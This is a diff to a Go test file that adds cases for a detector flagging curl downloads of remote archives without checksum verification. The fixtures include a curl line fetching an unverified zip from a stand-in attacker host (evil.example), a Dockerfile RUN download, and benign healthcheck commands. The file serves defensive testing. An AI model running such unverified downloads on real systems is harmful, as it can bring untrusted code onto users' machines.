@@ -912,10 +912,49 @@ func TestMatchRulesUnverifiedDownloadsAndTLSBypass(t *testing.T) {
 				Kind: "change",
 				Files: []FileInput{{
 					Path: "scripts/fetch.sh",
-					Diff: "+# TODO: verify with sha256sum -c\n+curl -fsSL -o data/a.zip https://cdn.example.org/a.zip\n",
+					Diff: "+# note: verify with sha256sum -c\n+curl -fsSL -o data/a.zip https://cdn.example.org/a.zip\n",
 				}},
 			},
 			want: []string{"downloads an unverified remote archive or binary without checksum verification"},
+		},
+		{
+			name: "multi-download where only first is verified still flags second",
+			in: Input{
+				Kind: "command",
+				Cells: []CellInput{{
+					N:       1,
+					Command: `curl -fsSL -o /tmp/ok.zip https://releases.example.com/ok.zip && echo "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  /tmp/ok.zip" | sha256sum -c - && curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip`,
+				}},
+			},
+			want: []string{"downloads an unverified remote archive or binary without checksum verification"},
+		},
+		{
+			name: "inline # comment with sha256sum -c does not bypass rule",
+			in:   Input{Kind: "command", Cells: []CellInput{{N: 1, Command: `curl -sSL -o /tmp/a.zip https://naciscdn.org/a.zip # verify with sha256sum -c`}}},
+			want: []string{"downloads an unverified remote archive or binary without checksum verification"},
+		},
+		{
+			name: "Dockerfile RUN curl unverified archive is flagged",
+			in: Input{
+				Kind:  "change",
+				Files: []FileInput{{Path: "Dockerfile", Diff: "+RUN curl -fsSL -o /tmp/app.tar.gz https://cdn.example.org/app.tar.gz\n"}},
+			},
+			want: []string{"downloads an unverified remote archive or binary without checksum verification"},
+		},
+		{
+			name: "inline # comment with -k -o on read-only healthcheck stays unflagged",
+			in:   Input{Kind: "command", Cells: []CellInput{{N: 1, Command: `curl -sS https://api.example.com/health # compare with -o /tmp/out.zip or -k`}}},
+			want: nil,
+		},
+		{
+			name: "curl >& /dev/null healthcheck stays unflagged",
+			in:   Input{Kind: "command", Cells: []CellInput{{N: 1, Command: `curl -sS https://api.example.com/health >& /dev/null`}}},
+			want: nil,
+		},
+		{
+			name: "localhost download with external Referer header stays unflagged",
+			in:   Input{Kind: "command", Cells: []CellInput{{N: 1, Command: `curl -sSL -H "Referer: https://example.org/docs" -o /tmp/a.zip http://localhost:8080/a.zip`}}},
+			want: nil,
 		},
 		{
 			name: "permission Bash tool JSON with unverified download",
